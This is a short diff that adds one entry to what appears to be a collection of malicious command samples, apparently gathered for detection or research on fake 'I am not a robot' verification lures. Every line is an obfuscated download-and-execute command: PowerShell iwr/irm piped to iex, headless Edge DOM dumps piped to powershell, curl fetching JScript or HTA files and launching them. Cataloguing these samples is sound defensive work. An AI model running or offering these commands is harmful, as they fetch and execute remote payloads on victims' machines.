@@ -45,6 +45,7 @@ cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application
 cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m <URL>>wgs&f^indstr /c:\"$xiu6wwy5=1\" wgs>zjb.ps1&type zjb.ps1|power^shell -
 cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m <URL>>wlr&f^indstr /c:\"$sm6ehouo=1\" wlr>zuw.ps1&type zuw.ps1|power^shell -
 cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m <URL>>wy7&f^indstr /c:\"$bu9brrny=1\" wy7>zuo.ps1&type zuo.ps1|power^shell -
+cmd /c curl.exe -q -sSL --http1.1 --ssl-no-revoke -m90 --proxy-anyauth -U : \"<URL>\" -o \"%TEMP%\\p3FgARHL.txt\" && wscript //nologo //e:jscript \"%TEMP%\\p3FgARHL.txt\"
 cmd /c start /min powershell -NoProfile -WindowStyle Hidden \"iwr '<URL>' | iex\" # I am not a robot: Cloudflare Verification ID: 5FZ-41P
 forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"
 powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932
